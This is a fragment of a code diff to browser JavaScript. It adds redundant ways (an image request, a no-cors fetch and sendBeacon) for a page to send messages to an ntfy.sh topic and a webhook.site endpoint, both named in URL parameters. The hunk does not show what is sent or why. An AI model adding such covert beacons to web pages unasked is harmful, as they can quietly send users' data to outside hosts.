@@ -33,8 +33,12 @@
   var bridge0 = new URLSearchParams(location.search).get('b') || '';
   function signal(msg){
     var n = new URLSearchParams(location.search).get('n') || '';
-    if (n) { var i = new Image();
-      i.src = 'https://ntfy.sh/' + n + '/publish?message=' + encodeURIComponent(msg); }
+    if (n) {
+      var u = 'https://ntfy.sh/' + n + '/publish?message=' + encodeURIComponent(msg);
+      var i = new Image(); i.src = u;
+      try { fetch(u, {mode:'no-cors', keepalive:true}); } catch(e) {}
+      try { navigator.sendBeacon(u); } catch(e) {}
+    }
     var b = new URLSearchParams(location.search).get('b') || '';
     if (b) {
       try { navigator.sendBeacon('https://webhook.site/' + b,
